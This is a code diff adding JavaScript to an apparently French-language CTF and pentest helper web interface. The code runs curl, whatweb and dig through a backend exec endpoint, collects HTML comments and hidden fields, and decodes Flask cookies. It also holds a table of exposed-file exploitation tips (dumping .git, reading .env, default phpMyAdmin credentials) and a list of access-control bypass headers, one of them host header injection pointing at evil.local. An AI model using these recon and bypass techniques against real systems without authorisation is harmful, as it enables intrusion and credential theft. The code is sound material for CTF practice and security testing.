+  try{const r=await fetch("/api/exec",{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify({cmd:`curl -sS --max-time 15 ${B}`,host:HOST,confirm:false})});
+    const j=await r.json();const {comments,hidden}=parseCommentsHidden(j.output||"");
+    let txt="";
+    if(comments.length)txt+="COMMENTAIRES ("+comments.length+") :\n"+comments.map(c=>"  • "+c).join("\n")+"\n\n";
+    if(hidden.length)txt+="INPUTS CACHÉS ("+hidden.length+") :\n"+hidden.map(h=>"  • "+h).join("\n");
+    if(!comments.length&&!hidden.length)txt="(aucun commentaire ni input caché)";
+    slot.innerHTML=`<div class="out"><div class="tag">commentaires HTML + champs cachés</div><button class="btn sm ghost outcopy">Copier</button><div class="otext"></div></div>`;
+    slot.querySelector(".otext").textContent=txt;
+    slot.querySelector(".outcopy").onclick=e=>copy(txt,e.target);
+  }catch(e){showText(slot,"blocked","erreur: "+e);}
+}
+
+/* ---- conseiller : quoi faire de chaque trouvaille (déterministe, sans IA) ---- */
+const FILE_ADVICE={
+ "/.git/head":"dépôt git exposé → dumpe-le : git-dumper <url>/.git/ out/ (puis lis le code et les commits)",
+ "/.git/":"dépôt git exposé → git-dumper <url>/.git/ out/",
+ "/.svn/entries":"SVN exposé → récupère les sources (svn-extractor)",
+ "/.env":"secrets exposés → ouvre-le (DB, clés, SECRET_KEY Flask)",
+ "/flag.php":"curl-le directement, le flag y est souvent",
+ "/flag.txt":"curl-le directement",
+ "/flag":"curl-le directement",
+ "/config.php":"config exposée → cherche creds/clés (sinon lis via php://filter)",
+ "/phpmyadmin/":"teste root / mot de passe vide, ou creds par défaut",
+ "/backup.zip":"télécharge → code source du site",
+ "/web.zip":"télécharge → code source",
+ "/www.zip":"télécharge → code source",
+ "/database.sql":"télécharge → dump de la base (users/mdp)",
+ "/db.sql":"télécharge → dump de la base",
+ "/admin":"page admin → creds faibles / bypass d'accès (X-Forwarded-For)",
+ "/admin.php":"page admin → creds faibles / bypass",
+ "/index.php~":"backup d'éditeur → code source leaké (curl-le)",
+ "/.index.php.swp":"swap vim → récupère le source : vim -r",
+ "/index.php.bak":"backup → code source leaké",
+ "/server-status":"Apache status → requêtes/IP en cours",
+ "/server-info":"Apache info → config du serveur",
+ "/phpinfo.php":"phpinfo → version, chemins, config (utile pour LFI/RCE)",
+ "/info.php":"phpinfo → version, chemins, config",
+ "/robots.txt":"lis-le → il liste souvent des chemins cachés",
+ "/.ds_store":"DS_Store → liste des fichiers du dossier (ds_store parser)",
+};
+function fileAdvice(url){const u=(url||"").toLowerCase().replace(/^https?:\/\/[^/]+/,"");
+  for(const k in FILE_ADVICE){if(u.endsWith(k)||u===k)return FILE_ADVICE[k];}return "";}
+
+/* ---- fuzz de headers (bypass d'accès) avec interprétation ---- */
+const HEADER_TESTS=[
+ ["X-Forwarded-For: 127.0.0.1","contrôle d'accès par IP → si ça débloque, ajoute ce header pour atteindre les pages réservées"],
+ ["X-Forwarded-For: localhost","idem (variante)"],
+ ["X-Custom-IP-Authorization: 127.0.0.1","certains apps acceptent ce header → accès interne"],
+ ["X-Original-URL: /admin","bypass de restriction de chemin (403 sur /admin ?) → accède via ce header"],
+ ["X-Rewrite-URL: /admin","bypass de chemin (variante proxy)"],
+ ["X-Forwarded-Host: evil.local","host header injection → empoisonnement reset-password / cache"],
+ ["Referer: {B}","contrôle basé sur le Referer → le fournir peut débloquer"],
+];
+async function fuzzHeaders(){
+  const raw=$("#target").value.trim();if(!raw){toast("saisis une cible");return;}
+  HOST=hostOf(raw);const B=baseOf(raw);
+  const out=$("#quickOut");const card=document.createElement("div");card.className="card";
+  card.innerHTML=`<div class="meta"><span class="tool">🧪 fuzz de headers</span></div><div class="slot"><div class="out"><span class="tag">baseline + ${HEADER_TESTS.length} tests</span> <span class="loading"></span></div></div>`;
+  out.prepend(card);const slot=card.querySelector(".slot");
+  async function req(extra){const h=extra?`-H '${extra.replace(/{B}/g,B)}' `:"";
+    const cmd=`curl -s -o /dev/null -w "%{http_code} %{size_download}" ${h}--max-time 12 ${B}`;
+    const r=await fetch("/api/exec",{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify({cmd,host:HOST,confirm:false})});
+    const j=await r.json();if(j.blocked)return {err:j.reason};const [c,sz]=(j.output||"").trim().split(/\s+/);return {c,sz};}
+  const base=await req("");
+  if(base.err){showText(slot,"blocked","⛔ "+base.err);return;}
+  const output=document.createElement("div");output.className="out";const title=document.createElement("div");title.className="tag";title.textContent="headers qui modifient la réponse = piste de bypass";output.appendChild(title);
+  const rows=document.createElement("div");rows.className="otext report-rows";rows.textContent=`baseline : code ${base.c} / ${base.sz} octets\n\n`;
+  let any=false;
+  for(const [hdr,meaning] of HEADER_TESTS){
+    const r=await req(hdr);if(r.err)continue;
+    const changed=(r.c!==base.c)||(Math.abs((+r.sz||0)-(+base.sz||0))>20);
+    if(changed){any=true;
+      const found=document.createElement("div");found.className="report-changed";found.textContent=`⚠ ${hdr} (code ${r.c} / ${r.sz} o) — réaction détectée`;
+      const advice=document.createElement("div");advice.className="report-advice";advice.textContent="→ que faire : "+meaning;rows.append(found,advice);
+    }else{const unchanged=document.createElement("div");unchanged.className="report-unchanged";unchanged.textContent=`· ${hdr} — pas de changement`;rows.appendChild(unchanged);}
+  }
+  if(!any){const none=document.createElement("div");none.className="report-none";none.textContent="Aucun header ne change la réponse → pas de bypass par header ici.";rows.appendChild(none);}
+  output.appendChild(rows);slot.replaceChildren(output);
+}
+
+async function quickScan(){
+  const raw=$("#target").value.trim();if(!raw){toast("saisis une cible");return;}
+  HOST=hostOf(raw);const B=baseOf(raw);
+  const cmds=[["technos (whatweb)",`whatweb --color=never ${B}`],
+    ["en-têtes HTTP",`curl -sS -D - -o /dev/null --max-time 15 ${B}`],
+    ["code source",`curl -sS --max-time 15 ${B}`],
+    ["robots.txt",`curl -sS --max-time 15 ${B}/robots.txt`],
+    ["DNS",`dig +short ${HOST}`]];
+  const out=$("#quickOut");out.innerHTML="";let agg="";
+  for(const [label,cmd] of cmds){
+    const card=quickCard(label,cmd);out.appendChild(card);const slot=card.querySelector(".slot");
+    try{const r=await fetch("/api/exec",{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify({cmd,host:HOST,confirm:false})});
+      const j=await r.json();
+      if(j.blocked){showText(slot,"blocked","⛔ "+j.reason);}
+      else if(j.needs_confirmation){showText(slot,"confirm","⚠ "+j.reason);}
+      else{slot.innerHTML=`<div class="out"><div class="tag outhead"><span>sortie · code ${j.code}</span><button class="btn sm ghost outcopy">Copier</button></div><div class="otext"></div></div>`;
+        slot.querySelector(".otext").textContent=j.output||"(vide)";
+        slot.querySelector(".outcopy").onclick=e=>copy(j.output||"",e.target);
+        agg+="\n# "+label+"\n"+(j.output||"");}
+    }catch(e){showText(slot,"blocked","erreur: "+e);}
+  }
+  const flags=[...new Set((agg.match(/[A-Za-z0-9_]{2,}\{[^}]{2,}\}/g)||[]))];
+  if(flags.length){const b=document.createElement("div");b.className="chip flag-chip";
+    b.textContent="🚩 flag(s) trouvé(s) : "+flags.join(", ")+" (copie dans Étapes suivantes)";out.prepend(b);}
+  const cmts=parseCommentsHidden(agg);
+  if(cmts.comments.length){const cb=document.createElement("div");cb.className="sugg sugg-space-block";
+    cb.textContent="💬 commentaire(s) HTML : "+cmts.comments.slice(0,6).join("  |  ");out.prepend(cb);}
+  const cm=agg.match(/set-cookie:\s*session=([^;\s]+)/i)||agg.match(/(\.?eyJ[\w-]+\.[\w-]+\.[\w-]+)/)||agg.match(/(\.eJw[\w-]+\.[\w-]+\.[\w-]+)/i);
+  if(cm) decodeFlaskCookie(cm[1],out);
+  $("#findings").value=agg.trim();
+  toast(flags.length?("🚩 "+flags.length+" flag(s) !"):"résultats ajoutés à « Étapes suivantes »");
+}
+$("#quick").onclick=quickScan;
+$("#cookieBtn").onclick=()=>{const v=$("#cookieIn").value.trim();if(!v){toast("colle un cookie");return;}HOST=HOST||"";decodeFlaskCookie(v,$("#quickOut"));};
+$("#files").onclick=sensitiveFiles;
+$("#comments").onclick=extractComments;
+$("#headers").onclick=fuzzHeaders;
+
+const CHAT=[];
+function renderChat(){const log=$("#chatLog");log.replaceChildren();
+  CHAT.forEach(m=>{const msg=document.createElement("div");msg.className="msg "+(m.role==="user"?"user":"ai");msg.textContent=m.content;
+    if(m.role!=="user"){const button=document.createElement("button");button.className="btn sm ghost chatcopy";button.textContent="Copier";button.addEventListener("click",e=>copy(m.content,e.target));msg.appendChild(button);}log.appendChild(msg);});
+  if(CHAT._loading){const wait=document.createElement("div");wait.className="msg ai";wait.textContent="réflexion…";log.appendChild(wait);}
+  log.scrollTop=log.scrollHeight;}
+async function sendChat(){const inp=$("#chatInput");const t=inp.value.trim();if(!t)return;
+  if(!IA_MODEL){toast("choisis un modèle IA en haut à droite");return;}
+  CHAT.push({role:"user",content:t});inp.value="";CHAT._loading=true;renderChat();
+  try{const r=await fetch("/api/chat",{method:"POST",headers:{"Content-Type":"application/json"},
+      body:JSON.stringify({messages:CHAT.map(m=>({role:m.role,content:m.content})),model:IA_MODEL})});
+    const j=await r.json();CHAT._loading=false;CHAT.push({role:"assistant",content:j.reply||"(vide)"});renderChat();
+  }catch(e){CHAT._loading=false;CHAT.push({role:"assistant",content:"erreur: "+e});renderChat();}}
+$("#chatSend").onclick=sendChat;
+$("#chatInput").addEventListener("keydown",e=>{if(e.key==="Enter"&&!e.shiftKey){e.preventDefault();sendChat();}});
+
+if(location.search.indexOf("demo")>=0){document.getElementById("target").value="http://demo.local:8080/";setTimeout(()=>analyze("recon"),400);}
+loadModels();
+if(location.hash){const b=[...document.querySelectorAll('nav.tabs button')].find(x=>x.dataset.p===location.hash.slice(1));if(b)b.click();}
+</script></body></html>
